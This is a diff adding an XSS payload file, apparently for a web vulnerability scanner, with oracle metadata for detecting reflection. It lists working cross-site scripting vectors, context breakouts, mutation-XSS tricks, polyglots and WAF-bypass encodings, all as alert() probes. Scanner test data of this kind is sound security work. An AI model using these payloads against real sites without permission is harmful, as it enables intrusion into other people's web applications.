@@ -1,0 +1,633 @@
+{
+  "schema_version": 2,
+  "category": "xss",
+  "name": "Cross-Site Scripting",
+  "payloads": [
+    {
+      "id": "xss_html_script_alert",
+      "payload": "<script>alert(1)</script>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "script-tag"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Classic script tag",
+      "description": "Baseline vector. Fails on any page that HTML-encodes < and >."
+    },
+    {
+      "id": "xss_html_img_onerror",
+      "payload": "<img src=x onerror=alert(1)>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "event-handler"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "IMG onerror"
+    },
+    {
+      "id": "xss_html_svg_onload",
+      "payload": "<svg onload=alert(1)>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "event-handler",
+        "svg"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "SVG onload"
+    },
+    {
+      "id": "xss_html_body_onpageshow",
+      "payload": "<body onpageshow=alert(1)>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "event-handler"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "BODY onpageshow"
+    },
+    {
+      "id": "xss_html_details_ontoggle",
+      "payload": "<details open ontoggle=alert(1)>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "event-handler",
+        "no-user-interaction"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "DETAILS ontoggle (fires without interaction)"
+    },
+    {
+      "id": "xss_html_marquee_onstart",
+      "payload": "<marquee onstart=alert(1)>x</marquee>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "event-handler"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "MARQUEE onstart"
+    },
+    {
+      "id": "xss_html_pointerover",
+      "payload": "<div onpointerover=alert(1)>x</div>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "event-handler",
+        "modern"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "PointerEvent handler (evades old handler blocklists)"
+    },
+    {
+      "id": "xss_html_animationend",
+      "payload": "<style>@keyframes x{to{opacity:0}}</style><div style=animation:x .1s onanimationend=alert(1)>x</div>",
+      "contexts": [
+        "html",
+        "css"
+      ],
+      "severity": "high",
+      "tags": [
+        "event-handler",
+        "modern",
+        "no-user-interaction"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "animationend handler (CSS animation trigger)"
+    },
+    {
+      "id": "xss_attr_break_double",
+      "payload": "\" onmouseover=\"alert(1)",
+      "contexts": [
+        "attribute_double_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "attribute_double_quote"
+      },
+      "requires_interaction": true,
+      "name": "Break out of double-quoted attribute"
+    },
+    {
+      "id": "xss_attr_break_single",
+      "payload": "' onmouseover='alert(1)",
+      "contexts": [
+        "attribute_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "attribute_single_quote"
+      },
+      "requires_interaction": true,
+      "name": "Break out of single-quoted attribute"
+    },
+    {
+      "id": "xss_attr_autofocus",
+      "payload": "\" autofocus onfocus=\"alert(1)",
+      "contexts": [
+        "attribute_double_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break",
+        "no-user-interaction"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "attribute_double_quote"
+      },
+      "name": "autofocus + onfocus (fires immediately)"
+    },
+    {
+      "id": "xss_attr_tag_break",
+      "payload": "\"><script>alert(1)</script>",
+      "contexts": [
+        "attribute_double_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Close attribute and tag, then script"
+    },
+    {
+      "id": "xss_js_string_single",
+      "payload": "';alert(1);//",
+      "contexts": [
+        "javascript_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "javascript_single_quote"
+      },
+      "name": "Break out of JS single-quoted string"
+    },
+    {
+      "id": "xss_js_string_double",
+      "payload": "\";alert(1);//",
+      "contexts": [
+        "javascript_double_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "javascript_double_quote"
+      },
+      "name": "Break out of JS double-quoted string"
+    },
+    {
+      "id": "xss_js_template_literal",
+      "payload": "${alert(1)}",
+      "contexts": [
+        "javascript_template_literal"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break",
+        "template-literal",
+        "modern"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "javascript_template_literal"
+      },
+      "name": "Template literal interpolation"
+    },
+    {
+      "id": "xss_js_block_break",
+      "payload": "};alert(1);//",
+      "contexts": [
+        "javascript"
+      ],
+      "severity": "medium",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "javascript"
+      },
+      "name": "Close a JS block then alert"
+    },
+    {
+      "id": "xss_url_javascript",
+      "payload": "javascript:alert(1)",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "url-scheme"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "url"
+      },
+      "requires_interaction": true,
+      "name": "javascript: URI"
+    },
+    {
+      "id": "xss_url_javascript_entity",
+      "payload": "java&#x09;script:alert(1)",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "url-scheme",
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "url"
+      },
+      "requires_interaction": true,
+      "name": "javascript: URI with tab entity (scheme filter bypass)"
+    },
+    {
+      "id": "xss_url_data_html",
+      "payload": "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+      "contexts": [
+        "url"
+      ],
+      "severity": "medium",
+      "tags": [
+        "data-uri"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "url"
+      },
+      "requires_interaction": true,
+      "name": "data: URI with base64 HTML"
+    },
+    {
+      "id": "xss_css_expression",
+      "payload": "</style><script>alert(1)</script>",
+      "contexts": [
+        "css"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Close a style block"
+    },
+    {
+      "id": "xss_textarea_break",
+      "payload": "</textarea><script>alert(1)</script>",
+      "contexts": [
+        "textarea"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Close a textarea"
+    },
+    {
+      "id": "xss_title_break",
+      "payload": "</title><script>alert(1)</script>",
+      "contexts": [
+        "title"
+      ],
+      "severity": "high",
+      "tags": [
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Close a title element"
+    },
+    {
+      "id": "xss_noscript_mxss",
+      "payload": "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "mutation-xss",
+        "modern"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Mutation XSS via noscript reparsing"
+    },
+    {
+      "id": "xss_math_mxss",
+      "payload": "<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "mutation-xss",
+        "modern"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Mutation XSS via MathML/SVG foreign content"
+    },
+    {
+      "id": "xss_template_jinja_escape",
+      "payload": "{{constructor.constructor('alert(1)')()}}",
+      "contexts": [
+        "html",
+        "angular"
+      ],
+      "severity": "high",
+      "tags": [
+        "template-injection",
+        "angular"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Angular/Vue expression sandbox escape"
+    },
+    {
+      "id": "xss_polyglot_0x_ward",
+      "payload": "javascript:/*--></title></style></textarea></script></xmp><svg/onload=+/\"//\"/+alert(1)//",
+      "contexts": [
+        "html",
+        "attribute_double_quote",
+        "javascript",
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "polyglot",
+        "context-break"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "any"
+      },
+      "name": "0xSobky-style polyglot"
+    },
+    {
+      "id": "xss_waf_case_noise",
+      "payload": "<ScRiPt>alert(1)</ScRiPt>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Case-mangled tags",
+      "bypass_techniques": [
+        "case_variation"
+      ]
+    },
+    {
+      "id": "xss_waf_double_encoded",
+      "payload": "%253Cscript%253Ealert(1)%253C%252Fscript%253E",
+      "contexts": [
+        "url",
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Double URL encoding",
+      "bypass_techniques": [
+        "double_url_encoding"
+      ]
+    },
+    {
+      "id": "xss_waf_unicode_escape",
+      "payload": "<script>\\u0061lert(1)</script>",
+      "contexts": [
+        "html",
+        "javascript"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "unicode"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Unicode escape inside script",
+      "bypass_techniques": [
+        "unicode_escape"
+      ]
+    },
+    {
+      "id": "xss_waf_html_entity_decimal",
+      "payload": "&#60;img src=x onerror=alert(1)&#62;",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass",
+        "entity"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Decimal HTML entities",
+      "bypass_techniques": [
+        "html_entities"
+      ]
+    },
+    {
+      "id": "xss_waf_svg_animation",
+      "payload": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "svg",
+        "no-user-interaction"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "SVG SMIL animation trigger",
+      "bypass_techniques": [
+        "svg_vector"
+      ]
+    },
+    {
+      "id": "xss_waf_comment_split",
+      "payload": "<scr<script>ipt>alert(1)</scr</script>ipt>",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass",
+        "recursive-tag"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "Recursive tag removal bypass",
+      "bypass_techniques": [
+        "nested_tags"
+      ]
+    },
+    {
+      "id": "xss_waf_utf7",
+      "payload": "+ADw-script+AD4-alert(1)+ADw-/script+AD4-",
+      "contexts": [
+        "html"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass",
+        "utf-7"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "html"
+      },
+      "name": "UTF-7 encoded script (legacy IE/meta charset)",
+      "bypass_techniques": [
+        "utf7_encoding"
+      ]
+    },
+    {
+      "id": "xss_dom_innerhtml",
+      "payload": "<img src=x onerror=alert(1)>#<script>document.body.innerHTML+='<img src=x onerror=alert(2)>'</script>",
+      "contexts": [
+        "fragment"
+      ],
+      "severity": "medium",
+      "tags": [
+        "dom",
+        "fragment"
+      ],
+      "oracle": {
+        "type": "dom_sink"
+      },
+      "name": "DOM sink probe for location.hash flows"
+    },
+    {
+      "id": "xss_legacy_polyglot",
+      "payload": "javascript://%250Aalert(1)//\" onerror=alert(1)//",
+      "name": "Legacy context-breaking polyglot",
+      "contexts": [
+        "html",
+        "attribute_double_quote",
+        "javascript",
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "polyglot",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "reflection",
+        "context": "any"
+      },
+      "target_parameters": [
+        "q",
+        "search",
+        "url"
+      ],
+      "usage_guide": "Inject into any reflection; effective against weak sanitisers."
+    }
+  ]
+}
